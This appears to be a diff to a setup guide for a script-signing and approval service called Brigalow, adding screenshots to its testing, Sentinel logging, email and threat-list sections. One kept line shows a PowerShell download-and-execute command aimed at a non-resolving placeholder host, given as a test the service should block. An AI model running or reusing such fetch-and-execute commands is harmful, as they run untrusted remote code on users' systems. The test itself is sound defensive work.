@@ -283,11 +283,17 @@ You need two accounts: one that can submit and one that can approve. Add them to
 | Windows notices changes | Add a space to a signed script and check it | `HashMismatch` |
 | The vault's log is recording | Wait 20 minutes after the install. In the workspace, choose **Logs** and run `AZKVAuditLogs` | Entries with addresses that start with `10.60.` |
 
+This is what a signed script looks like:
+
+![A signed script, ready to download](images/signed.png)
+
 This test script is safe, because the address doesn't exist, but Brigalow should block it:
 
 ```powershell
 Invoke-Expression (Invoke-WebRequest "https://example.invalid/setup.ps1").Content
 ```
+
+![A blocked script. The page names the line that caused it](images/blocked.png)
 
 ## Add timestamps
 
@@ -323,11 +329,15 @@ Brigalow signs in as its managed identity and sends each entry to a **data colle
 
 It can take a few minutes the first time.
 
+![The Sentinel page once it's connected](images/siem.png)
+
 ## Send email
 
 ![How a reviewer hears about a script](diagrams/mail-flow.png)
 
 {{email: Set it up in Azure}}
+
+![The Email page once it's working](images/email.png)
 
 ## Send email from another tenant
 
@@ -338,6 +348,8 @@ It can take a few minutes the first time.
 ![How threat lists are used](diagrams/threat-flow.png)
 
 {{threat-lists: Set it up in Azure}}
+
+![The Threat lists page](images/threats.png)
 
 # Get ready for production
 
